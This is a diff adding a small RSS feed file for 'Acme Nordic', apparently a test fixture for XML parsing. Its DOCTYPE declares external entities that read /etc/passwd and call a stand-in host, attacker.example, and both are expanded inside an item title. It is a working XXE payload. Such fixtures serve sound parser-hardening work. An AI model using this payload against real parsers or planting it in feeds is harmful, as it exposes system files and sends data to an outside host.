@@ -1,0 +1,9 @@
+<?xml version="1.0" encoding="UTF-8"?>
+<!DOCTYPE rss [
+  <!ENTITY xxe SYSTEM "file:///etc/passwd">
+  <!ENTITY remote SYSTEM "http://attacker.example/steal">
+]>
+<rss version="2.0"><channel><title>Acme Nordic</title><link>https://acme-nordic.example/</link>
+<item><title>&xxe; Acme Nordic lanserar &remote;</title><link>https://acme-nordic.example/nyheter/xxe/</link>
+<pubDate>Thu, 10 Sep 2026 08:00:00 +0000</pubDate></item>
+</channel></rss>
